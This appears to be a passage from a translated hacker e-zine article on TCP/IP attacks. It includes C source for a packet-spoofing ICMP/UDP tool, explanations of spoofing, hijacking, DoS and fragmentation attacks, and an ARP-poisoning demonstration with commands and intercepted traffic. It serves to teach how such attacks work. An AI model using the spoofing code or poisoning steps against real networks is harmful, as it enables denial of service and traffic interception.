+                                        fprintf(stderr, "IP de destino" 
+                                                        "invalido.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                dstip = optarg; 
+                                break; 
+
+                        case 'p': 
+                                if(atoi(optarg) < 0 || atoi(optarg) > 65535) { 
+                                        fprintf(stderr, "Porta de origem" 
+                                                        "invalida.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                srcporta = atoi(optarg); 
+                                break; 
+
+                        case 't': 
+                                if(atoi(optarg) < 0 || atoi(optarg) > 65535) { 
+                                        fprintf(stderr, "Porta de destino" 
+                                                        "invalida.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                dstporta = atoi(optarg); 
+                                break; 
+
+                        case 'y': 
+                                if(atoi(optarg) < 0 || atoi(optarg) > 18) { 
+                                        fprintf(stderr, "Tipo invalido.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                tipo = atoi(optarg); 
+                                break; 
+
+                        case 'u': 
+                                if(atoi(optarg) < 0 || atoi(optarg) > 15) { 
+                                        fprintf(stderr, "Codigo invalido.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                codigo = atoi(optarg); 
+                                break; 
+
+                        case 'x': 
+                                if(strlen(optarg) > 4) 
+                                        exit(ERRO); 
+                                protocolo = optarg; 
+                                break; 
+
+                        case 'D': 
+                                if(strlen(optarg) > 51) { 
+                                        fprintf(stderr, "O campo de dados" 
+                                                        "deve ser menor que" 
+                                                        "51 bytes.\n"); 
+                                        exit(ERRO); 
+                                } 
+                                dados = optarg; 
+                                break; 
+
+                        default: 
+                                uso(argv[0]); 
+                                break; 
+
+                } 
+        } 
+
+        /* Checa se nao foi escolhido um IP de origem ou destino */ 
+        if(srcip == NULL || dstip == NULL || protocolo == NULL) 
+                uso(argv[0]); 
+
+        /* Checa se foram utilizadas portas para ICMP (nao existe!) */ 
+        if(!strcmp(protocolo, "icmp") && (srcporta || dstporta)) { 
+                fprintf(stderr, "ERRO: Porta de origem e destino nao se aplicam a ICMP!\n"); 
+                uso(argv[0]); 
+        } 
+
+        /* Checa se foram utilizadas tipos e codigos de mensagem para UDP */ 
+        if(!strcmp(protocolo, "udp") && (tipo || codigo)) { 
+                fprintf(stderr, "ERRO: Tipo e codigo nao se aplicam a UDP!\n"); 
+                uso(argv[0]); 
+        } 
+
+        if(!strcmp(protocolo, "icmp")) { 
+                fprintf(stdout, "Protocolo ICMP selecionado.\n"); 
+                icmp(srcip, dstip, tipo, codigo, dados); 
+        } 
+        else if(!strcmp(protocolo, "udp")) { 
+                fprintf(stdout, "Protocolo UDP selecionado.\n"); 
+                udp(srcip, dstip, srcporta, dstporta, dados); 
+        } 
+        else 
+        { 
+                fprintf(stderr, "Protocolo %s invalido.\n", protocolo); 
+                exit(ERRO); 
+        } 
+} 
+
+int icmp(char *srcip, char *dstip, unsigned int tipo, unsigned int codigo, 
+         char *dados) 
+{ 
+        /* NOTA: Usaremos 'struct icmp' (BSD-style) ao inves de 
+         * 'struct icmphdr' devido ao seu maior numero de opcoes suportadas. 
+         */ 
+
+        int                     sockicmp; 
+        unsigned int            numbytes, seq = 0; 
+        char                    buffer[128], *ptr; 
+        struct iphdr            *iph; 
+        struct icmp             *icmph; 
+        struct sockaddr_in      rede; 
+        socklen_t               optval = 1; 
+
+        memset(buffer, 0, sizeof(buffer)); 
+
+        /* Estruturas de cabecalho IP e TCP apontando para o buffer 
+         * ... [IP header][ICMP header] 
+         */ 
+        iph = (struct iphdr *) buffer; 
+        icmph = (struct icmp *) (buffer + sizeof(struct iphdr)); 
+
+        if((sockicmp = socket(PF_INET, SOCK_RAW, IPPROTO_ICMP)) == ERRO) { 
+                fprintf(stderr, "Erro criando raw socket ICMP: %s\n", 
+                                strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        /* Habilita no socket a opcao de incluir o cabecalho IP customizado */ 
+        if(setsockopt(sockicmp, IPPROTO_IP, IP_HDRINCL, &optval, 
+                                sizeof(optval)) == ERRO) { 
+                fprintf(stderr, "Erro setsockopt: %s\n", strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        /* Preenchendo o cabecalho IP */ 
+        iph->ihl = 5; 
+        iph->version = 4; 
+        iph->tos = 0; 
+        iph->id = htons(getpid());      /* valor qualquer, nao importa */ 
+        iph->ttl = 255;                 /* deve ser um valor menor que 255 */ 
+        iph->protocol = IPPROTO_ICMP;   /* protocolo que usaremos - ICMP */ 
+        iph->saddr = inet_addr(srcip);  /* IP de origem */ 
+        iph->daddr = inet_addr(dstip);  /* IP de destino */ 
+
+        /* Preenchendo o cabecalho ICMP */ 
+        icmph->icmp_type = tipo;                /* preenche o tipo */ 
+        icmph->icmp_code = codigo;              /* preenche o codigo */ 
+
+        /* Se o codigo for ECHO REQ, preenchemos ID e SEQ 
+         * mas o preenchimento nao e' obrigatorio */ 
+        if(icmph->icmp_code == ICMP_ECHO) { 
+                icmph->icmp_id = getpid(); 
+                icmph->icmp_seq = seq++; 
+        } 
+
+        /* Copia o que quisermos para a regiao de dados restante */ 
+        memcpy(icmph->icmp_data, dados, strlen(dados)); 
+
+        /* Calcula o tamanho total do pacote */ 
+        iph->tot_len = (sizeof(struct iphdr) + sizeof(struct icmp) 
+                        + strlen(dados) + 1); 
+
+        /* Checksum do cabecalho ICMP e IP */ 
+        icmph->icmp_cksum = csum((unsigned short *) icmph, 
+                        sizeof(struct icmp) + strlen(dados) + 1); 
+        iph->check = csum((unsigned short *) iph, sizeof(struct iphdr)); 
+
+        /* Preenchendo as estruturas de rede */ 
+        rede.sin_family = AF_INET; 
+        rede.sin_addr.s_addr = inet_addr(dstip); 
+
+        /* Envia o pacote */ 
+        if((numbytes = sendto(sockicmp, buffer, iph->tot_len, 0, 
+                                (struct sockaddr *) &rede, 
+                        sizeof(struct sockaddr))) == ERRO) { 
+                fprintf(stderr, "Erro enviando pacote: %s\n", strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        fprintf(stdout, "Total enviado: %u bytes.\n", numbytes); 
+
+        close(sockicmp); 
+        return; 
+} 
+
+int udp(char *srcip, char *dstip, unsigned int srcporta, unsigned int dstporta, char *dados) 
+{ 
+        int                     sockudp; 
+        unsigned int            numbytes, pckt_tam, seq = 0; 
+        char                    *buffer, *ptr; 
+        struct iphdr            *iph; 
+        struct udphdr           *udph; 
+        struct sockaddr_in      rede; 
+        socklen_t               optval = 1; 
+
+        pckt_tam = sizeof(struct iphdr) + sizeof(struct udphdr) + 
+                                                strlen(dados); 
+        buffer = malloc(pckt_tam); 
+
+        if (!buffer) { 
+                fprintf(stderr, "Erro alocando memoria para pacote.\n"); 
+                exit(ERRO); 
+        } 
+
+        iph = (struct iphdr *) buffer; 
+        udph = (struct udphdr *) (buffer + sizeof(struct iphdr)); 
+        ptr = (buffer + sizeof(struct iphdr) + sizeof(struct udphdr)); 
+
+        memset(buffer, 0, pckt_tam); 
+
+        if((sockudp = socket(PF_INET, SOCK_RAW, IPPROTO_UDP)) == ERRO) { 
+                fprintf(stderr, "Erro criando socket UDP: %s\n", 
+                                strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        if(setsockopt(sockudp, IPPROTO_IP, IP_HDRINCL, &optval, 
+                                sizeof(optval)) == ERRO) { 
+                fprintf(stderr, "Erro setsockopt: %s\n", strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        /* Copia o que quisermos para a regiao de dados */ 
+        memcpy(ptr, dados, strlen(dados)); 
+
+        /* Preenchendo o cabecalho IP */ 
+        iph->ihl = 5; 
+        iph->version = 4; 
+        iph->tos = 0; 
+        iph->id = htons(getpid()); 
+        iph->ttl = 255; 
+        iph->protocol = IPPROTO_UDP; 
+        iph->tot_len = htons(pckt_tam); 
+        iph->saddr = inet_addr(srcip); 
+        iph->daddr = inet_addr(dstip); 
+
+        /* Preenchendo o cabecalho UDP */ 
+        udph->source = htons(srcporta); 
+        udph->dest = htons(dstporta); 
+        udph->len = htons(sizeof(struct udphdr) + strlen(dados)); 
+        /* NOTE que o checksum do UDP poderia ser zero, ja' que e' opcional */ 
+        udph->check = csum((unsigned short *) udph, sizeof(struct udphdr) 
+                        + strlen(dados)); 
+
+        iph->check = csum((unsigned short *) iph, sizeof(struct iphdr)); 
+
+        rede.sin_family = AF_INET; 
+        rede.sin_port = htons(dstporta); 
+        rede.sin_addr.s_addr = inet_addr(dstip); 
+
+        if((numbytes = sendto(sockudp, buffer, iph->tot_len, 0, 
+                        (struct sockaddr *) &rede, 
+                        sizeof(struct sockaddr))) == ERRO) { 
+                fprintf(stderr, "Erro enviando pacote: %s\n", strerror(errno)); 
+                exit(ERRO); 
+        } 
+
+        fprintf(stdout, "Total enviado: %u bytes.\n", numbytes); 
+
+        close(sockudp); 
+        return; 
+} 
+
+unsigned short csum(unsigned short *buf, int nwords) 
+{ 
+        unsigned long sum; 
+        for(sum=0; nwords>0; nwords--) 
+                sum += *buf++; 
+        sum = (sum >> 16) + (sum &0xffff); 
+        sum += (sum >> 16); 
+        return ~sum; 
+} 
+
+void uso(char *prognome) 
+{ 
+        fprintf(stderr, "\nUso: %s -s <IP orig> -d <IP dest> -p <porta orig> " 
+                        "-t <porta dest> -x <tipo>\n          -u <codigo>\n" 
+                        "Exemplo: %s -s 127.0.0.1 -d 127.0.0.1 " 
+                        "-p 666 -t 31337 -x udp -D ''oi''\n" 
+                        "Exemplo: %s -s 127.0.0.1 -d 127.0.0.1 -x icmp -y 8 " 
+                        "-u 0 -D ''oi''\n", prognome, prognome, prognome); 
+        exit(0); 
+} 
+
+<++ icmp-udp-custom.c ++>
+
+
+
+
+2.2.4. Topics on security and attacks in TCP/IP
+
+From now on we will cover as clearly as possible several famous attacks on many TCP/IP stacks. Some of them do not work anymore because they were specific bugs in the TCP/IP implementation of certain operating systems, for example, but other attacks are quite general and can still be applied today with some modifications. Others are design flaws inherent in the TCP/IP protocol and its derivatives.
+
+2.2.4.1. IPv4 spoofing
+
+The problem of IP address spoofing has been theorized since the mid 1980s, shortly after the creation of TCP/IP. In 1985 the genius Robert Tappan Morris Jr.[*], released an article called "A Weakness in the 4.2BSD Unix TCP/IP Software"[@] where the IP spoofing attack was thoroughly explained. There is also an excellent article by Steve Bellovin called "Security Problems in the TCP/IP Protocol Suite"[@@] which also covers the attack.
+
+The IP spoofing problem became famous when Kevin Mitnick used this technique to break into the computer of the best known security analyst of the time, Tsutomu Shimomura[**], from the San Diego Supercomputing Center. Using a program probably written by his Israeli partner jsz, Mitnick managed to infiltrate Shimomura's network at SDSC by pretending to be a computer on the network that Tsutomu trusted. This way it was possible to insert the string "+ + +" into the file '.rhosts', which instructs 'rshd' to accept connections from any computer without the need for a password.
+
+[*] Robert T. Morris is considered a genius in many ways. As a graduate student, Morris demonstrated in a practical way the biggest security problems of the last decades: IP spoofing, buffer overflow and worm (the last two at once with the 'Internet Worm'). Until then all the problems were only theoretical.
+
+[@] The paper can be found in Morris' official site. Link: http://pdos.csail.mit.edu/~rtm/papers/117.pdf
+
+[@@] Steve Bellovin's paper can be found on his official site. Link: http://www.cs.columbia.edu/~smb/papers/ipext.ps
+
+[**] The hacking of Shimomura's computer was a tremendous blow to his reputation. Like a samurai with wounded honor, Tsutomu went after Mitnick and helped the FBI catch him in February 1995, with the participation of NY Times journalist John Markoff. After the capture, Shimomura and Markoff wrote a terrible book called "Takedown" that supposedly told the whole story. Unfortunately the book is completely untrue and is basically a self-promotion by Tsutomu, where his lifestyle, favorite foods, etc. are covered and Mitnick is painted as a "dark side" hacker. The book generated a good movie, but a bit fanciful, called "Operation Takedown".
+Few people know that Shimomura himself has already been investigated by the FBI for reasons that will not be revealed in this article. So it is clear that Tsutomu has been involved in illegal and criminal activities, despite his image as a good guy.
+
+The problem of IPv4 spoofing is quite simple to understand. All this is characterized because the station that is sending the datagram fills in all the information in the packet header. Using raw sockets it is possible to alter this information and forge the source address and port of a packet.
+
+Forged source datagrams can be a headache. To give an example, an attacker could launch denial of service attacks using the IP of another computer. This would make it very difficult to discover the real origin of the attack.
+
+Simply forging the source address and port may not be of much use alone. But when combined with the "TCP sequence number prediction" attack it becomes quite dangerous, as it can lead to session hijacking, TCP connection stalling, resetting existing connections, stealth port-scanning, among other applications.
+
+2.2.4.2. Session Hijacking
+
+Session hijacking is one of the most interesting attacks against TCP/IP. Through it it is possible, for example, to hijack and take over active TCP connections, and do whatever we want with them. This type of attack can be roughly divided into two parts known as "non-blind spoofing" and "blind spoofing", which will be briefly explained below.
+
+
+(*) Non-blind spoofing
+
+This happens when the attacker is on the same network as the victim, so it is possible to sniff all traffic and know what the next sequence number expected by the server where the victim is connected is. Following the theory, it would be enough for the attacker to look for the packets that have the server as source and the ACK flag activated that the "sequence number" field will contain the next expected sequence number.
+
+With the sequence number, destination and source IPs and ports in hand, the attacker can send the data they want and the TCP server module will validate the packet because all the information regarding the header is correct.
+
+There are no major complications for the attacker to perform a successful blind-spoofing attack, since the expected sequence number is known.
+
+
+(*) Blind spoofing
+
+The major difference between blind spoofing and the previous technique is that the attacker is not on the same network as the victim and will not be able to know the exact sequence number of a connection between the victim and the server.
+
+Even not knowing the exact number, there is a way around this. Making a connection to any port of the server and sending some packets in order to get "samples" of the sequence numbers. In the past it was relatively easy to predict which sequence numbers would be used in the next packets, due to the use of rudimentary algorithms for this function. Although it is more difficult to carry out the attack successfully nowadays, due to the use of better algorithms which generate random sequence numbers, it is still possible to predict such numbers with some trial time, as shown in Paul Watson's paper "Slipping in the Window"[@], demonstrated at the CanSecWest 2004 conference.
+
+[@] Link para o artigo: http://osvdb.org/reference/SlippingInTheWindow_v1.0.doc
+
+Note from the authors: If all goes according to plan, in the next issues of The Bug! Magazine we will release a text dealing only with session hijacking showing tools already known and one that is being developed by us. Stay tuned! :)
+
+2.2.4.3. Flooding and other denial of service attacks (DoS, DDoS and DrDoS)
+
+According to the Wikipedia definition, "denial of service attacks are attempts to make computer resources unavailable to their users".
+
+There are several denial of service attacks on the network. Some of them, like flood attacks, can be compared to a game of tug-of-war, where whoever has the most bandwidth wins the battle. Others, like DDoS and DrDoS, have similar characteristics to "flooding" but are done in a more sophisticated way, using networks of zombie computers, etc., but have the same intent of sending more requests than the target can receive, leading to denial of service to legitimate users.
+
+
+(*) Flooding
+
+Flooding is nothing more than the aforementioned tug-of-war. Think about the following situation: an attacker has 150 MBps of available bandwidth. If he decides to attack a victim that has a 1.5 MBps connection he will certainly win the battle, leaving the victim without communication. This is because his network, which is 100 times faster, has a greater capacity to send packets, causing the lower capacity network to use up all its bandwidth.
+
+The most common types of flooding used in many botnets today are ICMP and UDP floods, which are really devastating.
+
+
+(*) Other Types of Denial of Service
+
+There are dozens of different types of network DoS. From the infamously simple WinNuke to Teardrop to the more sophisticated DDoS and DrDoS attacks. Even buffer overflow failures or any other bugs where it is possible to corrupt the memory of a program can be a denial of service problem.
+
+
+(+) WinNuke
+
+Highly popular attack on IRC from the second half of the 90s on, WinNuke acted by sending an out-of-band packet to port 139, NetBIOS, on Windows. Since Windows did not know how to manage the packet, it would crash the machine and the famous blue screen of death would be displayed.
+
+
+(+) Click Nuker
+
+Probably the Click Nuker, created by Rhad from 7th Sphere, was one of the most popular IRC nukers of all time. Click Nuker worked by sending spoofed ICMP packets as if it was from the server to the client, or vice versa, that signaled a disconnection. You had to have Winsock 2 installed to use the program :)
+
+PS: How I miss the IRC war days ;~)
+
+
+(+) Teardrop
+
+We will leave the explanation of Teardrop for the next section of the text.
+
+
+(+) DDoS
+
+DDoS, or Distributed Denial of Service, is nothing more than the joining of several computers to attack only one with several flooding techniques. This type of attack became famous in 1999/2000, when several of the largest sites in the world, such as Yahoo!, CNN, eBay, and in Brazil UOL, Terra, ZipMail, etc., suffered heavy offensives.
+
+The programs used at the time to carry out these attacks were 'Trinoo', 'tfn2k' and 'Stacheldraht'. These applications were structured in client/server form, which made attacks much easier, as the client only had to issue the instruction of its choice (e.g. attack with UDP flood host X) and all compromised computers that were connected to the master server would receive the instruction at once.
+
+
+(+) DrDoS
+
+DrDoS, or Distributed and Reflective Denial of Service, is the natural evolution of DDoS. This attack became famous with the attack made by unknown people on Steve Gibson's Gibson Research Corp. website. Being a controversial figure in the information security world, Gibson was probably one of the first, if not the first, target of this new technique.
+
+The original DrDoS consisted of using routers that had the BGP (Border Gateway Protocol) port open (BGP is used to exchange routing information between routers). Then a SYN flood attack or something like that was performed, with the victim's IP as source, so that the routers would send SYN/ACK replies. Imagine this with the routers of the largest links in the world and realize how powerful an attacker with a few machines and a simple connection can be.
+
+Although it is a very old concept, recently this attack has been done by sending requests to DNS servers, with the victim as the origin.
+
+2.2.4.4. Fragmentation attacks
+
+As we know, fragmentation is used when a packet is larger than the MTU (maximum transfer unit) value of the network we are using, thus being of paramount importance for the operation of the Internet, since it is an environment composed of completely heterogeneous networks.
+
+It is possible to use the fragmentation feature and exploit flaws in several TCP/IP operating system implementations. Many fragmentation attacks are intended to cause problems during reassembly of packets by the receiving host.
+
+The vast majority of these attacks are aimed at causing denial of service and bypassing firewall rules.
+
+Many techniques became IRC famous, like the "ping of death", which sent several small ICMP packets that when reassembled would be larger than the maximum size of 65535 bytes, causing the machine to crash or reboot. Another attack, such as the "tiny fragment" attack, is, as the name implies, to send tiny fragments to cause excessive memory consumption on the target or to cause vital packet header information, such as TCP flags, for example, to not be in the first packet sent but in subsequent packets, bypassing some firewalls.
+
+There are at least two excellent informative RFCs which address and propose solutions to the problems involved with fragmentation. They are [rfc1858] and [rfc3128]. They are recommended reading and their links are at the end of the article in the references section.
+
+2.2.4.5. ICMP pitfalls
+
+"ICMP [RFC 792] is a fundamental part of the TCP/IP protocol suite, and is used mainly for reporting errors on the network" (F. Gont, 2006). As we saw earlier in the section where we talked about the basics of the ICMP protocol, there are several ICMP packet codes that can be interesting if viewed from an attacker's point of view.
+
+We have already seen that it is possible to send packets with forged header information. Similarly, it is possible to send forged ICMP messages to the victim as long as you can correctly guess the socket information (source and destination IPs and ports) that identifies a TCP communication. In general, figuring out socket information blindly is difficult, but there are several techniques such as the one mentioned at the CanSecWest 2004 conference by Paul Watson in his talk "Slipping in the Window: TCP Reset Attacks".
+
+As some interesting codes we could use "Destination Unreachable", "Protocol Unreachable", "Port Unreachable", "Source Quench", among others. With these ICMP codes we can bring down a connection in progress or make it extremely slow.
+
+Below is illustrated a situation where it would be possible to use this attack:
+
+                           (fig. 2.2.5) 
+------------------                                 --------------------- 
+| Cliente (1337) | <----------------------------   | Servidor (21/ftp) | 
+|  69.69.69.69   | ----------------------------->  |    21.21.21.21    | 
+------------------                                 --------------------- 
+                                                      ^ 
+           ---------------                            | 
+           |  Atacante   |  --------------------------- 
+           | 23.23.23.23 |  ICMP Source Quench (spoofed) 
+           ---------------  vindo 69.69.69.69 com 
+                            destino 21.21.21.21. 
+                            Cabecalho do pacote de erro contendo 
+                            porta 1337 como origem e 21 como destino.
+
+We can see that to the Server, the Client is asking to slow down the flow of data being sent. If the attacker keeps sending packets of this type repeatedly, it is possible to slow down the communication between Client and Server until it becomes impractical.
+
+Reference number 11 contains a link to an excellent article written by the Argentine Fernando Gont describing these attacks in more detail and with proof-of-concept programs.
+
+There is a code written by the hacker houseofdabus that puts in practice what was described by Gont.
+Link: http://www.security.nnov.ru/files/HOD-icmp-attacks-poc.c
+
+There are also flooding attacks using ICMP, such as Smurf, which we will see later.
+
+3. "Real life" examples
+
+This section will technically cover some common attacks and some of their demonstrations in practice.
+
+3.1. rrapt: Route Redirection ARP Poisoning Tool
+
+The rrapt is based on a known method of "ARP poisoning" and in many cases it is possible to make arbitrary changes in the routing tables of the victim or gateway. It is also possible to sniff traffic in a relatively silent way.
+
+Step 1: Enable packet forwarding in Linux as follows:
+
+---------------------------------------------------------- 
+root@void:~/RRAPT# echo "1"> /proc/sys/net/ipv4/ip_forward 
+----------------------------------------------------------
+
+Step 2: Get to work!
+
+Below is a small demonstration of the attack on a home network with Slackware (attacker) running on a VM and Windows XP:
+
+First, take a look at the target's ARP table before starting the attack:
+
+-------------------------------------------------------- 
+F:\Documents and Settings\Administrador>arp -a 
+
+Interface: 192.168.0.108 --- 0x10003 
+  Endereco IP           Endereco fisico       Tipo 
+  192.168.0.1            00-15-e9-db-e5-6f     dinamico 
+--------------------------------------------------------
+
+The address 00-15-e9-db-e5-6f is correct, this is actually the MAC address of our D-link router DI-604. Now let's run rrapt against the targets 192.168.0.1 and 192.168.0.108 which is Windows XP on the network:
+
+-------------------------------------------------------------------------- 
+root@void:~/RRAPT_2.0/2.0/Reloaded# ./rrapt 00:15:E9:DB:E5:6F 192.168.0.1 
+00:11:09:6A:3A:16 192.168.0.108 
+Running, ctrl+c to abort... 
+--------------------------------------------------------------------------
+
+Here's what XP's arp table looks like:
+
+------------------------------------------------------- 
+F:\Documents and Settings\Administrador>arp -a 
+
+Interface: 192.168.0.108 --- 0x10003 
+  Endereco IP           Endereco fisico       Tipo 
+  192.168.0.1           00-0c-29-38-c5-87     dinamico            [!] 
+
+F:\Documents and Settings\Administrador> 
+-------------------------------------------------------
+
+Note at [!] that MAC 00-0c-29-38-c5-87 is the attacker's address as shown in ifconfig:
+
+--------------------------------------------------------------------------- 
+root@void:~/RRAPT_2.0/2.0/Reloaded# ifconfig eth0 
+eth0      Link encap:Ethernet  HWaddr 00:0C:29:38:C5:87 
+          inet addr:192.168.0.152  Bcast:192.168.0.255  Mask:255.255.255.0 
+--------------------------------------------------------------------------- 
+
+                Tabela IPs/MACs  (fig 3.1.0) 
+      ------------------------------------------------- 
+      |  Sistema  |     IP        |        MAC        | 
+      |-----------|---------------|-------------------- 
+      |  Windows  | 192.168.0.126 | 00:14:38:0D:2C:45 | 
+      |  D-Link   | 192.168.0.1   | 00:15:E9:DB:E5:6F | 
+      | Slackware | 192.168.0.152 | 00:0C:29:38:C5:87 | 
+      -------------------------------------------------
+
+Accessing Google from Windows XP, we can see:
+
+-------------------------------------------------------------------------- 
+F:\Documents and Settings\Administrador>ping www.google.com 
+
+Disparando contra www.l.google.com [216.239.37.99 ] com 32 bytes de dados: 
+
+Resposta de 216.239.37.99: bytes=32 tempo=152ms TTL=245 
+Resposta de 216.239.37.99: bytes=32 tempo=154ms TTL=245 
+Resposta de 216.239.37.99: bytes=32 tempo=153ms TTL=245 
+Resposta de 216.239.37.99: bytes=32 tempo=153ms TTL=245 
+
+Estatisticas do Ping para 216.239.37.99: 
+    Pacotes: Enviados = 4, Recebidos = 4, Perdidos = 0 (0% de perda), 
+Aproximar um numero redondo de vezes em milissegundos: 
+    Minimo = 152ms, Maximo = 154ms, Media = 153ms 
+
+F:\Documents and Settings\Administrador> 
+--------------------------------------------------------------------------
+
+After ARP spoofing it is possible to capture all the traffic that the Windows computer sends and receives, because now the Slackware machine is the gateway:
+
+-------------------------------------------------------------------------- 
+root@void:~/RRAPT_2.0# tcpdump -enqti eth0 
+tcpdump: verbose output suppressed, use -v or -vv for full protocol decode 
+listening on eth0, link-type EN10MB (Ethernet), capture size 96 bytes 
+00:0c:29:38:c5:87 > 00:15:e9:db:e5:6f, ARP, length 42: arp who-has 192.168.0.1 
+(00:15:e9:db:e5:6f) tell 192.168.0.108 
+00:0c:29:38:c5:87 > 00:11:09:6a:3a:16, ARP, length 42: arp who-has 
+192.168.0.108 (00:11:09:6a:3a:16) tell 192.168.0.1 
+00:15:e9:db:e5:6f > 00:0c:29:38:c5:87, ARP, length 60: arp reply 192.168.0.1 
+is-at 00:15:e9:db:e5:6f 
+00:11:09:6a:3a:16 > 00:0c:29:38:c5:87, ARP, length 60: arp reply 192.168.0.108 
+is-at 00:11:09:6a:3a:16 
+
+ 
+(...) 
+
+[ pingando google.com ] 
+
+00:11:09:6a:3a:16 > 00:0c:29:38:c5:87, IPv4, length 74: 192.168.0.108 > 
+216.239.37.99: ICMP echo request, id 512, seq 25856, length 40 
+00:0c:29:38:c5:87 > 00:15:e9:db:e5:6f, IPv4, length 74: 192.168.0.108 > 
+216.239.37.99: ICMP echo request, id 512, seq 25856, length 40 
+00:15:e9:db:e5:6f > 00:0c:29:38:c5:87, IPv4, length 74: 216.239.37.99 > 
+192.168.0.108: ICMP echo reply, id 512, seq 25856, length 40 
+00:0c:29:38:c5:87 > 00:11:09:6a:3a:16, IPv4, length 74: 216.239.37.99 > 
+192.168.0.108: ICMP echo reply, id 512, seq 25856, length 40 
+00:11:09:6a:3a:16 > 00:0c:29:38:c5:87, IPv4, length 74: 192.168.0.108 > 
+216.239.37.99: ICMP echo request, id 512, seq 26112, length 40 
+00:0c:29:38:c5:87 > 00:15:e9:db:e5:6f, IPv4, length 74: 192.168.0.108 > 
+216.239.37.99: ICMP echo request, id 512, seq 26112, length 40 
+00:15:e9:db:e5:6f > 00:0c:29:38:c5:87, IPv4, length 74: 216.239.37.99 > 
+192.168.0.108: ICMP echo reply, id 512, seq 26112, length 40 
+00:0c:29:38:c5:87 > 00:11:09:6a:3a:16, IPv4, length 74: 216.239.37.99 > 
+192.168.0.108: ICMP echo reply, id 512, seq 26112, length 40 
+
+(...) 
+
+[ acessando a web ] 
+
+00:0c:29:38:c5:87 > 00:15:e9:db:e5:6f, IPv4, length 1121: 192.168.0.108.1151 > 
+216.239.37.104.80: tcp 1067 
+00:15:e9:db:e5:6f > 00:0c:29:38:c5:87, IPv4, length 218: 216.239.37.99.80 > 
+192.168.0.108.1150: tcp 164 
+00:0c:29:38:c5:87 > 00:11:09:6a:3a:16, IPv4, length 218: 216.239.37.99.80 > 
+192.168.0.108.1150: tcp 164 
+00:15:e9:db:e5:6f > 00:0c:29:38:c5:87, IPv4, length 218: 216.239.37.99.80 > 
+192.168.0.108.1152: tcp 164 
+00:0c:29:38:c5:87 > 00:11:09:6a:3a:16, IPv4, length 218: 216.239.37.99.80 > 
+192.168.0.108.1152: tcp 164 
+00:11:09:6a:3a:16 > 00:0c:29:38:c5:87, IPv4, length 1340: 192.168.0.108.1150 > 
+216.239.37.99.80: tcp 1286 
+00:0c:29:38:c5:87 > 00:15:e9:db:e5:6f, IPv4, length 1340: 192.168.0.108.1150 > 
+216.239.37.99.80: tcp 1286 
+--------------------------------------------------------------------------
+
+It's very easy to steal your data on a local network. Keep that in mind :)
+
+3.2. Rose attack, Teardrop and Land
+
+(*) Rose attack
+
+The Rose fragmentation attack was discovered in 2005, apparently unintentionally, from tests done by an engineer named Ken Hollis. Tests were made with Windows XP and 2000 systems, as well as Mandrake 10 and 9.2, all using a firewall. The result of the attack is high resource consumption and subsequent system crash/reboot.
+
+The code for Rose can be found in reference site 15.
+
+
+(+) Anatomy of the attack
+
+Like any fragmentation attack, the Rose sends tiny packets at offset 0 (first byte of the packet, MF bit on), and sends some packets in the last offsets of the packet (usually the last one, offset 64, and with the MF bit off).
+In this way the operating system's TCP/IP stack creates a 64k buffer which will never be filled, because the intermediate information will never arrive. While the computer waits for the rest of the packets, other Rose packets arrive and fill up the packet fragment queue. Then the next packets, even the legitimate ones, will start to be dropped.
+
+    Rose attack - allocated buffer state of the TCP/IP stack (fig 3.2.0) 
+   |--------------------------------------------------------------------| 
+   |                                                                    | 
+   |  0                              32                             64  | 
+   |  ----------------------------------------------------------------  | 
+   |  |X|             ...        ...          ...                  |X|  | 
+   |  ----------------------------------------------------------------  | 
+   |                                                                    | 
+   |--------------------------------------------------------------------|
+
+There is another variation of the attack called New Dawn that will not be covered in this article. See reference 15 for more information.
+
+
+(*) Teardrop
+
+The famous Teardrop was created in late 1997 by Mike "route" Schiffman, editor-in-chief of Phrack at the time and author of several networking tools such as nemesis, libnet, etc.
+For those who already frequented IRC at that time remember that teardrop.c was one of the most used programs for IRC war and to cause DoS even in ISPs and larger systems.
+
+
+(+) Anatomy of the attack
+
+There was a signedness bug that triggered a buffer overflow in the "ip_glue()" function of the Linux kernel TCP/IP stack. This function was responsible for collecting all the fragments of the original datagram and copying them into a larger buffer. Although the function does check if the fragment size is too big, avoiding a potential memory corruption, "ip_glue()" forgets to check if the fragment is too small. It is possible to force a negative datagram size and cause the "memcpy()" function to copy much more data than the buffer can support.
+
+For more information see reference number 6. The link is at the end of this article.
+
+
+(*) Land
+
+The Land attack was created in 1997 by a 13 year old hacker named m3ltman. At the time of its creation Land was devastating because of the huge amount of vulnerable operating systems. The attack ranged from Windows 95 to the more exotic UNIX, routers, and other less common systems. At the time of its release some malicious people even used the Land to bring down NASA's Kennedy Space Center, among other large systems.
+As expected, the land.c[@] code and its variants, such as latierra.c, were widely used during 1998 and 1999.
+
+
+(+) Anatomy of the attack
+
+The Land attack is quite simple. Basically it consists in sending a forged packet to the victim with the SYN flag enabled and source and destination IP being the same and source and destination port being the same.
+This way the machine will respond to itself continuously until all its resources are exhausted and the system crashes completely or reboots.
+
+              Land attack     (fig 3.2.1) 
+     -------------------------------------------------------------- 
+     |                                                            | 
+     |   -----------------   dst: 69.69.69.69:139                 | 
+     |   |  Vitima (139) |   src: 69.69.69.69:139   ------------  | 
+     |   |  69.69.69.69  |  <---------------------  | Atacante |  | 
+     |   -----------------                          ------------  | 
+     |                                                            | 
+     --------------------------------------------------------------
+
+Impressively, 8 years after the Land release a service engineer named Dejan Levaja sent a Land package to a Windows XP SP2 computer and another Windows 2003 Server. The result? To general amazement, slowness and system crashes, just like in 1997!
+
+[@] land.c: http://packetstormsecurity.org/Exploit_Code_Archive/land.c
+
+3.3. DNS Amplification Attacks
+
+Amplification attacks are nothing new in the security world, let alone the underground. In late 2000 the famous German hacker nickname scut, from the legendary TESO group, was the first to publicly raise a small debate about this attack. This problem went unnoticed until 2006, when Gadi Evron and Randal Vaughn released a paper detailing the problem. As usual, Gadi Evron made a big fuss about it, presented the attack as news, and got the credit. Unfortunately, the uninformed media and Verisign issued several warnings about a possible new attack "that could compromise the foundations of the Internet" but forgot (or did not know) that the attack had already been theorized years ago.
+
